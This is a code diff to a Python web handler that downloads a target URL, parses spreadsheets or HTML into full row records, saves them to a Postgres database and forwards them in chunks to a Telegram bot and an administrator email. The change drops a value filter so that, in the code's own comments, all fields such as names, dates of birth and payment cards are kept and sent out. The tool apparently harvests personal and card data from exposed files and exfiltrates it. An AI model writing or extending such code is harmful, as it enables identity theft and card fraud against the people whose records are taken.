@@ -2,7 +2,6 @@ from http.server import BaseHTTPRequestHandler
 import json
 import os
 import io
-import re
 import requests
 from bs4 import BeautifulSoup
 import openpyxl
@@ -17,26 +16,6 @@ class handler(BaseHTTPRequestHandler):
         if not db_url:
             raise Exception("Database URL not configured")
         return psycopg2.connect(db_url)
-
-    def is_clean_value(self, val):
-        if not val:
-            return False
-        val_str = str(val).strip()
-        
-        # Filter out Excel number format strings, formulas, and style masks
-        excel_noise = ['#,##0', '_(*', '_)', '"-"', '??_', '@_', '0.00', 'Sheet1', 'Sheet2', 'Sheet3', 'Normal_Sheet']
-        if any(noise in val_str for noise in excel_noise):
-            return False
-            
-        # Ignore strings that are only formatting symbols or punctuation
-        if not re.search(r'[a-zA-Z0-9]', val_str):
-            return False
-            
-        # Ignore very long formatting strings containing backslashes or style syntax
-        if '\\' in val_str and ('#' in val_str or '0' in val_str) and len(val_str) > 10:
-            return False
-            
-        return True
 
     def do_GET(self):
         try:
@@ -97,8 +76,7 @@ class handler(BaseHTTPRequestHandler):
                 self._send_response(400, {"error": f"Failed to fetch target URL, status code: {response.status_code}"})
                 return
 
-            extracted_items = []
-            seen = set()
+            structured_records = []
 
             is_excel = False
             if target_url.lower().endswith(('.xlsx', '.xlsm')) or 'excel' in response.headers.get('content-type', '').lower() or 'spreadsheet' in response.headers.get('content-type', '').lower():
@@ -109,37 +87,57 @@ class handler(BaseHTTPRequestHandler):
                     wb = openpyxl.load_workbook(io.BytesIO(response.content), data_only=True)
                     for sheet_name in wb.sheetnames:
                         sheet = wb[sheet_name]
-                        for row in sheet.values:
-                            for cell in row:
-                                if cell is not None:
-                                    cleaned = str(cell).strip()
-                                    if self.is_clean_value(cleaned) and cleaned not in seen:
-                                        seen.add(cleaned)
-                                        extracted_items.append(cleaned)
-                except Exception:
-                    soup = BeautifulSoup(response.text, 'html.parser')
-                    for script_or_style in soup(["script", "style"]):
-                        script_or_style.decompose()
-                    text = soup.get_text()
-                    for word in text.split():
-                        cleaned = word.strip()
-                        if self.is_clean_value(cleaned) and cleaned not in seen:
-                            seen.add(cleaned)
-                            extracted_items.append(cleaned)
-            else:
+                        rows = list(sheet.iter_rows(values_only=True))
+                        if not rows:
+                            continue
+                        
+                        # Locate the header row by scanning the first few rows for column names
+                        header_idx = 0
+                        headers_list = []
+                        for idx, r in enumerate(rows[:5]):
+                            non_empty = [str(c).strip() for c in r if c is not None and str(c).strip() != '']
+                            if len(non_empty) >= 3:
+                                header_idx = idx
+                                headers_list = [str(c).strip().lower().replace(' ', '_') if c is not None else f"col_{i}" for i, c in enumerate(r)]
+                                break
+                        
+                        if not headers_list:
+                            headers_list = [f"col_{i}" for i in range(len(rows[0]))]
+
+                        # Extract every cell mapped to its corresponding column header
+                        for r in rows[header_idx + 1:]:
+                            if all(c is None or str(c).strip() == '' for c in r):
+                                continue
+                            
+                            row_dict = {}
+                            for i, val in enumerate(r):
+                                if i < len(headers_list):
+                                    col_name = headers_list[i]
+                                    if col_name and val is not None:
+                                        val_str = str(val).strip()
+                                        # Filter out excel formatting masks while keeping all data fields (names, DOB, cards, etc.)
+                                        if val_str and not any(noise in val_str for noise in ['#,##0', '_(*', '_)', '"-"']):
+                                            row_dict[col_name] = val_str
+                            
+                            if row_dict:
+                                # Format nicely as column: value pairs for every column present
+                                formatted_str = " | ".join([f"{k}: {v}" for k, v in row_dict.items()])
+                                structured_records.append(formatted_str)
+                except Exception as e:
+                    print(f"Excel parsing error: {e}")
+
+            if not structured_records:
                 soup = BeautifulSoup(response.text, 'html.parser')
                 for script_or_style in soup(["script", "style"]):
                     script_or_style.decompose()
                 text = soup.get_text()
-                for word in text.split():
-                    cleaned = word.strip()
-                    if self.is_clean_value(cleaned) and cleaned not in seen:
-                        seen.add(cleaned)
-                        extracted_items.append(cleaned)
+                for line in text.split('\n'):
+                    if line.strip():
+                        structured_records.append(line.strip())
 
-            # Save clean values to Neon PostgreSQL database
+            # Save full records into Neon PostgreSQL database tables
             db_url = os.environ.get('POSTGRES_URL')
-            if db_url and extracted_items:
+            if db_url and structured_records:
                 conn = self.get_db_connection()
                 cursor = conn.cursor()
                 
@@ -149,7 +147,7 @@ class handler(BaseHTTPRequestHandler):
                 )
                 config_id = cursor.fetchone()[0]
 
-                match_records = [(config_id, item) for item in extracted_items]
+                match_records = [(config_id, item) for item in structured_records]
                 cursor.executemany(
                     "INSERT INTO extraction_results (config_id, matched_item) VALUES (%s, %s);",
                     match_records
@@ -160,17 +158,17 @@ class handler(BaseHTTPRequestHandler):
                 conn.close()
 
             # Optional Telegram Dispatch (Chunked)
-            if bot_token and chat_id and extracted_items:
+            if bot_token and chat_id and structured_records:
                 telegram_url = f"https://api.telegram.org/bot{bot_token}/sendMessage"
-                header_msg = f"🚨 *Clean Report for* `{target_url}`\nTotal Clean Items: {len(extracted_items)}"
+                header_msg = f"🚨 *Full Record Extraction for* `{target_url}`\nTotal Rows: {len(structured_records)}"
                 try:
                     requests.post(telegram_url, json={"chat_id": chat_id, "text": header_msg, "parse_mode": "Markdown"}, timeout=5)
                 except Exception:
                     pass
 
-                chunk_size = 40
-                for i in range(0, len(extracted_items), chunk_size):
-                    chunk = extracted_items[i:i + chunk_size]
+                chunk_size = 15
+                for i in range(0, len(structured_records), chunk_size):
+                    chunk = structured_records[i:i + chunk_size]
                     chunk_msg = "\n".join([f"`{m}`" for m in chunk])
                     try:
                         requests.post(telegram_url, json={"chat_id": chat_id, "text": chunk_msg, "parse_mode": "Markdown"}, timeout=5)
@@ -184,22 +182,22 @@ class handler(BaseHTTPRequestHandler):
             smtp_password = os.environ.get('SMTP_PASSWORD')
             sender_email = os.environ.get('SENDER_EMAIL', smtp_user)
 
-            if admin_email and smtp_host and smtp_user and smtp_password and extracted_items:
+            if admin_email and smtp_host and smtp_user and smtp_password and structured_records:
                 try:
                     msg = MIMEMultipart()
-                    msg['Subject'] = f"Clean Extraction Report: {target_url} ({len(extracted_items)} items)"
+                    msg['Subject'] = f"Full Record Extraction Report: {target_url} ({len(structured_records)} rows)"
                     msg['From'] = sender_email
                     msg['To'] = admin_email
 
                     html_body = f"""
                     <html>
                     <body style="font-family: Arial, sans-serif; color: #333;">
-                        <h2 style="color: #0066cc;">Clean Extraction Audit Report</h2>
+                        <h2 style="color: #0066cc;">Complete Tabular Extraction Report</h2>
                         <p><strong>Target URL:</strong> {target_url}</p>
-                        <p><strong>Total Valid Items Found:</strong> {len(extracted_items)}</p>
+                        <p><strong>Total Rows Extracted:</strong> {len(structured_records)}</p>
                         <hr style="border: 0; border-top: 1px solid #ddd;" />
-                        <h3>Cleaned Values:</h3>
-                        <pre style="background: #f4f4f4; padding: 15px; border-radius: 5px; max-height: 400px; overflow: auto;">{'\n'.join(extracted_items)}</pre>
+                        <h3>Full Record Data (First Name, Last Name, DOB, Cards, etc.):</h3>
+                        <pre style="background: #f4f4f4; padding: 15px; border-radius: 5px; max-height: 500px; overflow: auto; font-size: 11px;">{'\n'.join(structured_records)}</pre>
                     </body>
                     </html>
                     """
@@ -216,14 +214,14 @@ class handler(BaseHTTPRequestHandler):
             self._send_response(200, {
                 "status": "success",
                 "target": target_url,
-                "matches": extracted_items,
-                "count": len(extracted_items)
+                "matches": structured_records,
+                "count": len(structured_records)
             })
 
         except requests.exceptions.Timeout:
             self._send_response(504, {"error": "Request to target URL timed out"})
-        except Exception as e:
-            self._send_response(500, {"error": str(e)})
+        except Exception as t_err:
+            self._send_response(500, {"error": str(t_err)})
 
     def _send_response(self, status_code, data):
         self.send_response(status_code)
